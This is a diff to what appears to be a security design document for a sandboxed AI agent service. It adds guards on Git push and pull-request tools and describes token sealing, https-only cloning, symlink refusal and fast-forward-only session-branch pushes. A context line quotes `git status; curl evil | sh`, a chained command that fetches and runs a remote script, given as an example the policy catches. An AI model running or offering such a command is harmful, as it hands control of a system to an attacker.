@@ -193,6 +193,9 @@ Firecracker) lets commands reach only `sandbox.egress.allowed_hosts` on
   `git status; curl evil | sh`.
 * A session's `auto_approve` can only turn `ask` into `allow`. It can never
   override `deny`.
+* `git_push` and `create_pull_request` are guarded: only a rule naming them
+  exactly can allow them. A `*` allow rule or `policy.default: allow` turns
+  into `ask` for them.
 * Approvals are durable rows that can be decided exactly once
   (compare-and-set), can only be decided by the session owner or an admin, and
   are audited. An approval that times out counts as a denial.
@@ -553,6 +556,42 @@ Firecracker) lets commands reach only `sandbox.egress.allowed_hosts` on
   to 8 MiB.
 * Every change is audited with the actor `scim` (`scim.*`, `team.sync`,
   `user.delete` with `via: scim`).
+
+### Git repositories
+* Off by default, and refused at start-up without `encryption.key_env`:
+  each user's access and refresh tokens are sealed per row and column, never
+  returned by the API, never written to logs or the audit trail, and left out
+  of data exports.
+* The token never enters the sandbox. The server clones, fetches and pushes
+  itself with a pure-Go Git client (the images have no `git` binary), so a
+  hostile workspace can't read it from a credential helper, a remote URL or
+  the environment.
+* Only https to the configured host is possible: the client's file, ssh and
+  git transports are removed, and every request is checked against the
+  host's scheme and hostname before the token is attached. Remotes are built
+  in memory, so `.git/config` URL rewrites (`insteadOf`, `pushurl`) and extra
+  remotes in the workspace are ignored; alternates and a symlinked `.git` or
+  `HEAD` are refused, and the workspace is opened through `os.Root`, so
+  symlinks can't point the server outside it. Each operation has a byte
+  budget (`git.max_repo_bytes`) and a deadline (`git.timeout`).
+* Clones take one branch without tags into a staging directory outside the
+  workspace, then move in; a workspace that already has `.git` is refused.
+* Pushes go only to `git.branch_prefix` + a session branch that didn't exist
+  before the session's first push, as fast-forwards, never forced. The
+  default branch and other branches can't be written. Both writing tools
+  need approval or a rule that names them, and every push and pull request is
+  audited with the commit.
+* Hosts are configured by the admin only (https, or http on loopback);
+  `allowed_repos` limits which repositories can be cloned, listed or set as a
+  project default. API calls to the host are pinned to its web and API
+  hostnames, size-capped and time-limited, and their errors are shown without
+  URLs or tokens.
+* App sign-in uses PKCE and a random state whose hash is stored, used once,
+  expires after 10 minutes, and must come back to the same user and the same
+  browser (a cookie scoped to the callback path). OAuth tokens are refreshed
+  shortly before they expire, with compare-and-set so concurrent refreshes
+  don't lose a token. Disconnecting revokes the grant at the host where the
+  host supports it; deleting a user deletes their Git connections.
 
 ### Model reasoning
 * Claude's reasoning blocks are stored with the session's messages so they
